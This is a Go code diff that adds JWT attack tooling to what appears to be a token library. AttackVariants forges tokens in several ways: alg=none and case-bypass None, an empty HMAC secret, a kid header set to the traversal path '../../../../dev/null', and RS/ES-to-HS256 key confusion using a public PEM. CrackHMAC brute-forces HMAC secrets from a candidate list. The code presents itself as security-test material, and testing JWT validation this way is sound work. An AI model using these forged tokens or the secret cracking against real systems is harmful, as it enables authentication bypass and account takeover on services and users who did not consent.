@@ -180,3 +180,71 @@ func Verify(token string, secret []byte) (bool, error) {
 	mac.Write([]byte(t.SignedParts[0] + "." + t.SignedParts[1]))
 	return hmac.Equal(mac.Sum(nil), t.Signature), nil
 }
+
+// AttackVariant represents a security-test mutation of a JWT token.
+type AttackVariant struct {
+	Name        string `json:"name"`
+	Alg         string `json:"alg"`
+	Description string `json:"description"`
+	Token       string `json:"token"`
+}
+
+// AttackVariants generates standard JWT security test mutations (alg=none variants,
+// empty HMAC signature, kid traversal, and optional RS/ES->HS256 key confusion).
+func AttackVariants(token, publicPEM string) ([]AttackVariant, error) {
+	t, err := Decode(token)
+	if err != nil {
+		return nil, err
+	}
+	out := make([]AttackVariant, 0, 6)
+	add := func(name, alg, desc, headerJSON, secret string) {
+		if tok, sErr := Sign([]byte(headerJSON), []byte(t.PayloadJSON), alg, []byte(secret)); sErr == nil {
+			out = append(out, AttackVariant{Name: name, Alg: alg, Description: desc, Token: tok})
+		}
+	}
+	add("alg=none (lowercase)", "none", "Strips signature with alg:none", t.HeaderJSON, "")
+	add("alg=None (mixed case)", "None", "Strips signature with case-bypass alg:None", t.HeaderJSON, "")
+	add("Empty HMAC secret", "HS256", "Re-signs HS256 using an empty secret key", t.HeaderJSON, "")
+
+	// kid path traversal probe
+	var hdrMap map[string]any
+	if uErr := unmarshalObject([]byte(t.HeaderJSON), &hdrMap); uErr == nil {
+		hdrMap["kid"] = "../../../../dev/null"
+		if modHdr, mErr := json.Marshal(hdrMap); mErr == nil {
+			add("kid traversal (/dev/null)", "HS256", "Sets header kid=../../../../dev/null with empty HMAC secret", string(modHdr), "")
+		}
+	}
+
+	// Key confusion (RS/ES/PS -> HS256 using supplied PEM bytes as HMAC key)
+	if pem := strings.TrimSpace(publicPEM); pem != "" {
+		add("Key Confusion (HS256 + PEM)", "HS256", "Signs HS256 using the supplied RSA/EC public PEM bytes as secret", t.HeaderJSON, pem)
+		if !strings.HasSuffix(pem, "\n") {
+			add("Key Confusion (HS256 + PEM\\n)", "HS256", "Signs HS256 using PEM with trailing newline", t.HeaderJSON, pem+"\n")
+		}
+	}
+	return out, nil
+}
+
+// CrackHMAC tests candidates against an HMAC-signed JWT token and returns the matching secret.
+func CrackHMAC(token string, candidates []string) (string, bool, error) {
+	t, err := Decode(token)
+	if err != nil {
+		return "", false, err
+	}
+	if t.Unsigned {
+		return "", false, errors.New("jwt: token is unsigned (alg=none)")
+	}
+	hf, err := hashFor(t.Algorithm)
+	if err != nil {
+		return "", false, err
+	}
+	msg := []byte(t.SignedParts[0] + "." + t.SignedParts[1])
+	for _, secret := range candidates {
+		mac := hmac.New(hf, []byte(secret))
+		mac.Write(msg)
+		if hmac.Equal(mac.Sum(nil), t.Signature) {
+			return secret, true, nil
+		}
+	}
+	return "", false, nil
+}
